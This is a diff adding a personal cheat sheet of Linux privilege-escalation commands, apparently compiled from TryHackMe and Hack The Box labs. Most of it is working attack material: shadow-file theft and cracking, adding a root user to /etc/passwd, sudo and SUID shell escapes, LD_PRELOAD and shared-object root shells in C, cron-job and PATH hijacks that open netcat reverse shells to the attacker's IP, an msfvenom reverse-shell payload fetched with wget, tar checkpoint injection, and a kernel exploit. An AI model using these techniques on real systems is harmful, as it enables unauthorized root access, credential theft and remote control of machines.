@@ -1,0 +1,201 @@
+Linux Privilege Escalation
+
+hostname
+uname
+cat /proc/version
+cat /etc/issue
+ps
+ps -a
+ps axjf
+ps aux
+env
+sudo -l
+ls
+ls -la
+cat /etc/passwd
+cat /etc/passwd | cut -d ":" -f 1
+cat /etc/passwd | grep home
+cat /etc/passwd | grep /bin/bash
+history
+ifconfig
+ip route
+netstat
+netstat -l
+netstat -a
+netstat -ano
+find . -name flag1.txt
+find / -type d -name config
+
+
+#automate tools
+https://github.com/peass-ng/PEASS-ng?tab=readme-ov-file
+https://github.com/peass-ng/PEASS-ng/blob/master/linPEAS/README.md
+https://github.com/rebootuser/LinEnum
+https://github.com/sleventyeleven/linuxprivchecker
+https://github.com/The-Z-Labs/linux-exploit-suggester
+https://github.com/diego-treitos/linux-smart-enumeration
+mkdir linpeas
+cd linpeas
+wget https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh
+python -m http.server 1234
+wget http://192.168.1.20:1234/linpeas.sh
+chmod 777 linpeas.sh
+./linpeas.sh
+
+
+#Vulnerable Software
+MySQL --version
+MySQL 5 exploit udf
+
+
+
+#Weak File Permissions
+ls -la /etc/shadow
+1)cat /etc/shadow
+echo 'hash' > hash
+john hash --wordlist=/usr/share/wordlists/rockyou.txt
+2)nc -nvlp 4444 < /etc/shadow = server
+nc server-ip 4444 > shadowfile
+openssl passwd -6 tushar (make hash of password)
+
+nc -nvlp 4444 > /etc/shadow = server
+nc server-ip 4444 < shadowfile
+
+3)ls -la /etc/passwd
+cat /etc/passwd
+vim /etc/passwd (remove X from root to accesss without password) 90% chanse hai ye work kare
+
+4)openssl password -6 tushar (make hash of password and use for X)
+
+5)make new user like root (whoami = hash)
+iloveyou: $6$pKvNdcYOne12XnCB$5XEGY3gKY6YT/QKзjkaIYJ2Cc4yAv.i0tZIULAh3Wa8ECIsWo1ySES
+HXGKy/nGvDTqmUv1M400eD6d/QWpT6K.:0:0:root:/root:/bin/bash
+
+#sudo Misconfigurations/sudo-shell Escape sequences
+sudo -u kali id (we execute id command of kali-user)
+sudo -l (list which command we use)
+bin/more = more we can read file (sudo more /etc/shadow) = gtfobins
+sudo apache2 -f /etc/passwd
+sudo vim = :!id
+sudo vim = :!/bin/bash = shell-Escaping
+
+vim rootfile.c (_init{
+unsetenv("LD_PRELOAD");
+system("/bin/bash");
+})
+gcc -fPIC -shared -nostartfiles rootfile.c -o rootfile.o
+sudo LD_LIBRARY_PATH=/home/user/rootfile.o vim (list command vim,nano,more) = LD_PRELOAD=(environment variables)
+
+#Cron Job Exploitation = which file is running automaticly that is your cron jobs in linux
+1)cat /etc/crontab
+cd tmp
+ls -la (backup.tar.gz) = time is changing (tmp / opt folder me change hota hai ki us me koi file hai to us pe cronjob run hora ho)
+https://github.com/DominicBreuker/pspy = use tool to see cronjob
+cat /etc/crontab = to find file overwrite.sh
+find / -type -name overwrite.sh 2>/dev/null = locate
+ls -la /usr/local/bin/overwrite.sh
+nc -nvlp 4444 (local-machine)
+echo 'nc l-ip 4444 -e /bin/bash' > /usr/local/bin/overwrite.sh (server)
+
+2)PATH variable overtake
+cat /etc/crontab = you can see thare is 1 PATH=/home/user:/
+(tmp)vim /home/user/overwrite.sh =(cp /bin/bash /tmp/bash
+                                   chmod +s /tmp/bash) save
+chmod +x /home/user/overwrite.sh
+ls -la = you can see we make 1 file that is your bash after 1 minute
+/tmp/bash -p (-p = for disable protection)
+
+3)cat /etc/crontab (second file)
+la -la /usr/local/bin/compress.sh
+cat /usr/local/bin/compress.sh
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=tun0 LPORT=4444 -f elf -o shell.elf
+python3 -m http.server 8080
+wget http://ip:8080/shell.elf (server) homeuser
+chmod +x shell.elf
+nc -nvlp 4444 (local machine)
+(home)touch /home/user/--checkpoint=1
+touch  /home/user/--checkpoint=1-action=exec=shell.elf (make file then you will see we get rce)
+
+#misusing SUID/SGID Permissin
+1)la -la /bin/ping (SUID permission)
+find / -type f -a \( -perm -u+s -o -perm -g+s \) -exec ls -l {} \; 2> /dev/null (find SUID file) gcc=have SUID 
+/home/user/tools/suid/exim/cve-2016-1531.sh
+shell escaping = GTFobins = gcc
+gcc -wrapper /bin/sh,-s . =  you can we are root
+
+
+2)PATH variable injection
+find / -type f -a \( -perm -u+s -o -perm -g+s \) -exec ls -l {} \; 2> /dev/null
+ls -la /usr/local/bin/suid-env(costom file)
+strings /usr/local/bin/suid-env (to find vulnerable code)
+env (invarment variable)
+pwd
+echo -e '#!/bin/sh\nnc L-ip 4444 -e /bin/sh' > service
+chmod +x service
+echo $PATH (crentpath)
+PATH=/home/user:$PATH
+echo $PATH
+nc -nlvp 4444 (local machine)
+/usr/local/bin/suid-env (when we excute this we will get access)
+
+3)shared object overtake 
+find / -type f -a \( -perm -u+s -o -perm -g+s \) -exec ls -l {} \; 2> /dev/null
+ls -la /usr/local/bin/suid-so
+strings /usr/local/bin/suid-so
+strace /usr/local/bin/suid-so 2>&1 | grep /home/user/.config/libcalc.so (no file is thare)
+cd /home/user/.config (no config file)
+cd /home/user (make file .config)
+cd .config (make file libcalc.so)
+vim libcalc.so (=
+void shell() __attribute__((constructor));
+void shell(){system("/bin/sh");
+}
+)
+gcc -shared -fPIC libcalc.c -o libcalc.so
+/usr/local/bin/suid-so
+
+#SSH Keys, History Files and Config Files
+ls -la
+cat .bash_history
+cat myvpn.ovpn
+cat /etc/openvpn/auth.txt
+
+#Network File Share (NFS) Misconfigurations
+cat /etc/exports (configures file which share by nfs)
+ls /tmp (file which is share by nfs)
+
+#Kernel Exploit
+uname -a(kernel info)
+uname -r(version)
+linux 2.6.32-5amd64 exploit (search on google) = https://www.exploit-db.com/exploits/40839
+(tmp) wget http://ip/exploit.c
+gcc -pthread -lcrypt exploit.c -o exploit
+./exploit password
+ssh firefart@1p -oHostKeyAlgorithms=+ssh-rsa
+id
+
+#Automatic enumeration script linux Privilege Escalation
+cd tools/privesc-scriptsion
+la -la
+
+#tryhackme = linux privilege escalation
+#linux capabilities = task 8
+bash -i
+grtcap -r / 2>/dev/null (file jis per capabilities hai)
+gtfobins = vim = capabilities
+pwd
+./vim -c ':py3 import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")'
+id
+cp /bin/cat /home/karen/cat
+setcap CAP_DAC_READ_SEARCH=+ep /home/karen/cat
+cat /etc/shadow
+getcap /home/karen/cat
+/home/karen/cat /etc/shadow
+
+#Process Hijacking
+#hack the box = valentine
+ps aux
+/usr/bin/tmux -S /.devs/dev_sess
+
+#User Groups || Linux Privilege Escalation
+#tryhackme = UltraTech
